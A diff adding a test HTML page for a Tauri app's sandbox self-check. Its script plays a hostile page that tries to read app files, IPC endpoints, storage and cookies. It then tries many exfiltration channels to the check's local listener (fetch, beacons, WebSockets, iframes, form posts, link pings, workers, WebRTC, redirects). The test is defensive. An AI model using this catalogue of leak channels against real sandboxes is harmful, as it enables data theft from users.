@@ -1,0 +1,142 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>page</title>
+<p>A page run with its own scripts, as an attacker would write it (gui/src-tauri/src/sealed_check.rs).</p>
+<script>
+// The self-check of *Run this page's scripts* (gui/src-tauri/src/page_scripts.rs), inside the
+// page's own window: every read it must not get and every way out it knows, to the check's
+// listener on 127.0.0.1, which must hear nothing. It has no channel to the app: it reports by
+// its title, which the check alone listens to. "ok" is a refusal.
+"use strict";
+const port = __PORT__, other = __OTHER__, secret = __SECRET__;
+const leak = (name) => `http://127.0.0.1:${port}/leak/page-${name}`;
+const out = {};
+const within = (f) => Promise.race([Promise.resolve().then(f), new Promise((_, no) => setTimeout(() => no(new Error("timed out")), 3000))]);
+const check = async (name, f) => {
+  try {
+    out[name] = (await within(f)) === true ? "ok" : "failed";
+  } catch (err) {
+    out[name] = `failed: ${err?.message ?? err}`;
+  }
+};
+const refused = async (url) => {
+  try {
+    const r = await fetch(url);
+    return !r.ok && r.type !== "basic" && r.type !== "cors";
+  } catch {
+    return true;
+  }
+};
+const throws = (f) => {
+  try {
+    f();
+    return false;
+  } catch {
+    return true;
+  }
+};
+(async () => {
+  await check("inline_ran", () => true);
+  await check("own_file", async () => (await refused(location.href)) && (await refused(new URL("../file/0", location.href).href)));
+  await check("beside", () => refused(new URL("style.css", location.href).href));
+  await check("other_session", () => refused(other));
+  await check("app_files", () => refused(secret));
+  await check("app_page", async () => (await refused("tauri://localhost/index.html")) && (await refused("http://tauri.localhost/index.html")));
+  await check("ipc_fetch", async () => (await refused("ipc://localhost/sealed_check_ipc")) && (await refused("http://ipc.localhost/sealed_check_ipc")));
+  await check("storage", () => throws(() => localStorage.setItem("x", "1")) && throws(() => sessionStorage.setItem("x", "1")));
+  await check("indexeddb", () => throws(() => indexedDB.open("x")));
+  await check("cookie", () => throws(() => (document.cookie = "x=1")) || !document.cookie.includes("x=1"));
+  await check("no_opener", () => window.opener === null && window.top === window);
+  await check("popup", () => {
+    try {
+      return window.open(leak("popup")) === null;
+    } catch {
+      return true;
+    }
+  });
+  await check("no_invoke_key", () => !window.__TAURI_INTERNALS__?.postMessage && !JSON.stringify(Object.keys(window)).includes("INVOKE_KEY"));
+  // The app's calls by every channel a web view has: the app counts any that arrives.
+  const call = JSON.stringify({ cmd: "sealed_check_ipc", callback: 1, error: 2, payload: {}, options: {} });
+  for (const f of [() => window.__TAURI_INTERNALS__?.invoke?.("sealed_check_ipc", {}), () => window.ipc?.postMessage?.(call), () => window.webkit?.messageHandlers?.ipc?.postMessage?.(call), () => window.chrome?.webview?.postMessage?.(call)]) {
+    try {
+      await Promise.race([Promise.resolve().then(f), new Promise((ok) => setTimeout(ok, 500))]);
+    } catch {}
+  }
+  // Every way out, to the listener.
+  const tries = {
+    fetch: () => fetch(leak("fetch")).catch(() => {}),
+    xhr: () => {
+      const x = new XMLHttpRequest();
+      x.open("GET", leak("xhr"));
+      x.send();
+    },
+    beacon: () => navigator.sendBeacon?.(leak("beacon"), "x"),
+    websocket: () => new WebSocket(`ws://127.0.0.1:${port}/leak/page-websocket`),
+    eventsource: () => new EventSource(leak("eventsource")),
+    img: () => {
+      new Image().src = leak("img");
+    },
+    script: () => document.head.append(Object.assign(document.createElement("script"), { src: leak("script") })),
+    style: () => document.head.append(Object.assign(document.createElement("link"), { rel: "stylesheet", href: leak("style") })),
+    import: () => document.head.append(Object.assign(document.createElement("style"), { textContent: `@import url(${leak("import")}); body { background: url(${leak("background")}); }` })),
+    prefetch: () => document.head.append(Object.assign(document.createElement("link"), { rel: "prefetch", href: leak("prefetch") })),
+    preload: () => document.head.append(Object.assign(document.createElement("link"), { rel: "preload", as: "fetch", href: leak("preload") })),
+    preconnect: () => document.head.append(Object.assign(document.createElement("link"), { rel: "preconnect", href: `http://127.0.0.1:${port}` })),
+    dnsprefetch: () => document.head.append(Object.assign(document.createElement("link"), { rel: "dns-prefetch", href: `//127.0.0.1:${port}` })),
+    font: () => new FontFace("leak", `url(${leak("font")})`).load().catch(() => {}),
+    media: () => document.body.append(Object.assign(document.createElement("video"), { src: leak("media") })),
+    frame: () => document.body.append(Object.assign(document.createElement("iframe"), { src: leak("frame") })),
+    srcdoc: () => document.body.append(Object.assign(document.createElement("iframe"), { srcdoc: `<img src="${leak("srcdoc")}">` })),
+    object: () => document.body.append(Object.assign(document.createElement("object"), { data: leak("object") })),
+    embed: () => document.body.append(Object.assign(document.createElement("embed"), { src: leak("embed") })),
+    worker: () => new Worker(URL.createObjectURL(new Blob([`fetch("${leak("worker")}")`], { type: "text/javascript" }))),
+    form: () => {
+      const f = Object.assign(document.createElement("form"), { action: leak("form"), method: "post" });
+      document.body.append(f);
+      f.submit();
+    },
+    link: () => {
+      const a = Object.assign(document.createElement("a"), { href: leak("link") });
+      document.body.append(a);
+      a.click();
+    },
+    ping: () => {
+      const a = Object.assign(document.createElement("a"), { href: "#x", ping: leak("ping") });
+      document.body.append(a);
+      a.click();
+    },
+    download: () => {
+      const a = Object.assign(document.createElement("a"), { href: URL.createObjectURL(new Blob(["x"])), download: "sealed-leak.txt" });
+      document.body.append(a);
+      a.click();
+    },
+    webrtc: async () => {
+      const pc = new RTCPeerConnection({ iceServers: [{ urls: `stun:127.0.0.1:${port}` }] });
+      pc.createDataChannel("leak");
+      await pc.setLocalDescription(await pc.createOffer());
+    },
+  };
+  out.tried = {};
+  for (const [name, f] of Object.entries(tries)) {
+    try {
+      await within(f);
+      out.tried[name] = "ran";
+    } catch (err) {
+      out.tried[name] = `stopped: ${err?.name ?? err}`;
+    }
+  }
+  await new Promise((ok) => setTimeout(ok, 1000));
+  document.title = "probe:" + JSON.stringify(out);
+  // Last, the page tries to leave: by a refresh, by its address to the listener, to the app's
+  // files and to a document of its own making. The window's guard keeps it here, and the title
+  // it sets after says so.
+  document.head.append(Object.assign(document.createElement("meta"), { httpEquiv: "refresh", content: `0;url=${leak("refresh")}` }));
+  for (const to of [leak("navigate"), secret, "data:text/html,<title>left</title>", URL.createObjectURL(new Blob(["<title>left</title>"], { type: "text/html" }))]) {
+    await new Promise((ok) => setTimeout(ok, 300));
+    try {
+      location.href = to;
+    } catch {}
+  }
+  setTimeout(() => (document.title = "probe:still-here"), 2000);
+})();
+</script>
